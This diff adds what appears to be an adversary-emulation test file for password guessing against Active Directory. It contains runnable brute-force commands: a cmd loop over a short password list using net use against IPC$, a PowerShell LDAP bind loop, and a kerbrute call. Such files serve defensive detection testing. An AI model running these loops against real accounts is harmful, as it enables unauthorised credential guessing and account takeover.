@@ -1,0 +1,76 @@
+technique_id: T1110.001
+name: 'Brute Force: Password Guessing'
+platform: windows
+tests:
+- name: Brute Force Credentials of single Active Directory domain users via SMB
+  description: Attempts to brute force a single Active Directory account by testing
+    connectivity to the IPC$ share on a domain controller
+  command: 'echo Password1> passwords.txt
+
+    echo 1q2w3e4r>> passwords.txt
+
+    echo Password!>> passwords.txt
+
+    echo Spring2022>> passwords.txt
+
+    echo ChangeMe!>> passwords.txt
+
+    @FOR /F "delims=" %p in (passwords.txt) DO @net use %logonserver%\IPC$ /user:"%userdomain%\#{user}"
+    "%p" 1>NUL 2>&1 && @echo [*] #{user}:%p && @net use /delete %logonserver%\IPC$
+    > NUL
+
+    '
+  cleanup: ''
+  input_arguments:
+    user:
+      description: Account to bruteforce
+      type: string
+      default: '%username%'
+- name: Brute Force Credentials of single Active Directory domain user via LDAP against
+    domain controller (NTLM or Kerberos)
+  description: Attempt to brute force Active Directory domain user on a domain controller,
+    via LDAP, with NTLM or Kerberos
+  command: "if (\"#{auth}\".ToLower() -NotIn @(\"ntlm\",\"kerberos\")) {\n  Write-Host\
+    \ \"Only 'NTLM' and 'Kerberos' auth methods are supported\"\n  exit 1\n}\n\n[System.Reflection.Assembly]::LoadWithPartialName(\"\
+    System.DirectoryServices.Protocols\") | Out-Null\n$di = new-object System.DirectoryServices.Protocols.LdapDirectoryIdentifier(\"\
+    #{domain}\",389)\n\n$passwordList = Get-Content -Path \"#{passwords_path}\"\n\
+    foreach ($password in $passwordList){\n  $credz = new-object System.Net.NetworkCredential(\"\
+    #{user}\", $password, \"#{domain}\")\n  $conn = new-object System.DirectoryServices.Protocols.LdapConnection($di,\
+    \ $credz, [System.DirectoryServices.Protocols.AuthType]::#{auth})\n  try {\n \
+    \   Write-Host \" [-] Attempting ${password} on account #{user}.\"\n    $conn.bind()\n\
+    \    # if credentials aren't correct, it will break just above and goes into catch\
+    \ block, so if we're here we can display success\n    Write-Host \" [!] #{user}:${password}\
+    \ are valid credentials!\"\n  } catch {\n    Write-Host $_.Exception.Message\n\
+    \  }\n}\nWrite-Host \"End of bruteforce\"\n"
+  cleanup: ''
+  input_arguments:
+    user:
+      description: Account to bruteforce
+      type: string
+      default: $ENV:USERNAME
+    passwords_path:
+      description: List of passwords we will attempt to brute force with
+      type: path
+      default: PathToAtomicsFolder\T1110.001\src\passwords.txt
+    domain:
+      description: Active Directory domain FQDN
+      type: string
+      default: $env:UserDnsDomain
+    auth:
+      description: authentication method to choose between "NTLM" and "Kerberos"
+      type: string
+      default: NTLM
+- name: Password Brute User using Kerbrute Tool
+  description: Bruteforce a single user's password from a wordlist
+  command: "cd \"PathToAtomicsFolder\\..\\ExternalPayloads\"\n.\\kerbrute.exe bruteuser\
+    \ --dc #{domaincontroller} -d #{domain} $env:temp\\bruteuser.txt TestUser1 \n"
+  cleanup: ''
+  input_arguments:
+    domaincontroller:
+      description: Domain controller where test will be run
+      type: string
+      default: $ENV:userdnsdomain
+    domain:
+      description: Domain where you will be testing
+      type: string
+      default: $ENV:userdomain
